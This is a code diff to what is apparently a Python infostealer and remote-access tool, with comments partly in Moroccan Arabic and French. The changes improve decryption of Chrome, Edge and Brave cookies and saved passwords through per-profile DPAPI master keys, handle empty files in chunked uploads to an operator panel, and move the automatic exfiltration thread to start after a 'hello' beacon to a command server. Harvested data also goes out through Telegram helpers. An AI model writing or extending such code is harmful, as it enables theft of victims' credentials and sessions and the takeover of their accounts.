@@ -312,7 +312,9 @@ def _ctr(key, nonce, data):
 
 
 def _dec(val, key, host=""):
-    """Chrome v10/v11/v20 blob (cookie / password) -> clear text."""
+    """Chrome v10/v11/v20 blob (cookie / password) -> clear text.
+    v20 = app-bound encryption; DPAPI key alone may not suffice on newer Chrome.
+    Best-effort decrypt here; caller logs empty on failure."""
     if isinstance(val, str):
         return val
     if not val:
@@ -326,28 +328,55 @@ def _dec(val, key, host=""):
             return ""
         if host and p[:32] == hashlib.sha256(host.encode()).digest():
             p = p[32:]
-        return p.decode("utf-8", "replace")
+        try:
+            return p.decode("utf-8", "replace")
+        except Exception:
+            return ""
     return val.decode("utf-8", "replace")
 
 
+def _master_key_for(base):
+    """DPAPI master key dyal browser wa7ed (Chrome/Edge/Brave/...)."""
+    if os.name != "nt":
+        return None
+    p = os.path.join(base, "Local State")
+    if not os.path.isfile(p):
+        return None
+    try:
+        j = json.load(open(p, encoding="utf-8"))
+        raw = base64.b64decode(j["os_crypt"]["encrypted_key"])
+        if raw[:5] != b"DPAPI":
+            return None
+        return _dpapi(raw[5:])
+    except Exception:
+        return None
+
+
 def _master_key():
+    """Fallback: awwel key li tle9a (l'anciennes utilisations)."""
     if os.name != "nt":
         return None
     la = os.environ.get("LOCALAPPDATA", "")
     for b in (la + "\\Google\\Chrome\\User Data",
               la + "\\Microsoft\\Edge\\User Data",
               la + "\\BraveSoftware\\Brave-Browser\\User Data"):
-        p = os.path.join(b, "Local State")
-        if not os.path.isfile(p):
-            continue
-        try:
-            j = json.load(open(p, encoding="utf-8"))
-            k = _dpapi(base64.b64decode(j["os_crypt"]["encrypted_key"])[5:])
-            if k:
-                return k
-        except Exception:
-            pass
+        k = _master_key_for(b)
+        if k:
+            return k
     return None
+
+
+def _profile_root(prof):
+    """Profile dir -> User Data root (l'dossier li fih Local State)."""
+    p = prof
+    for _ in range(4):
+        if os.path.isfile(os.path.join(p, "Local State")):
+            return p
+        parent = os.path.dirname(p)
+        if parent == p:
+            break
+        p = parent
+    return prof
 
 
 # ---------------------------------------------------------------- paths
@@ -423,9 +452,9 @@ def _rootcopy(src, dst):
 
 # ---------------------------------------------------------------- harvest
 def _cookies(d):
-    key = _master_key()
     reps = []
     for lbl, prof in _browsers():
+        key = _master_key_for(_profile_root(prof))
         db = None
         for c in ("Network/Cookies", "Cookies"):
             p = os.path.join(prof, c)
@@ -464,9 +493,9 @@ def _cookies(d):
 
 
 def _passwords(d):
-    key = _master_key()
     reps = []
     for lbl, prof in _browsers():
+        key = _master_key_for(_profile_root(prof))
         db = os.path.join(prof, "Login Data")
         if not os.path.isfile(db):
             continue
@@ -689,7 +718,6 @@ def harvest(rid=None, mode="all"):
                 tg_doc(p, cap)
             tg_text("%s\n%s" % (cap, sum_txt))
             sent = True
-        # fallback (wla l'operateur mconnecté): sift l'panel
         if not sent or (rid and size <= 25 * 1024 * 1024):
             send_file(rid, tp)
         elif rid:
@@ -788,6 +816,10 @@ def send_file(rid, path):
     fid = secrets.token_hex(6)
     name = os.path.basename(path)
     out(rid, "[file] %s (%d b)\n" % (name, size))
+    if size == 0:
+        post({"t": "file", "id": rid, "fid": fid, "name": name, "i": 0,
+              "d": "", "last": True, "size": 0})
+        return True
     i = 0
     with open(path, "rb") as f:
         while True:
@@ -1166,15 +1198,15 @@ def handle(m):
 
 
 def main():
-    _mark()
-    threading.Thread(target=auto_exfil, daemon=True).start()
-
     back = 2
     while True:
         if post({"t": "hello", "info": info()}):
             break
         time.sleep(back)
         back = min(back * 2, 60)
+
+    _mark()
+    threading.Thread(target=auto_exfil, daemon=True).start()
 
     n = 0
     while True:
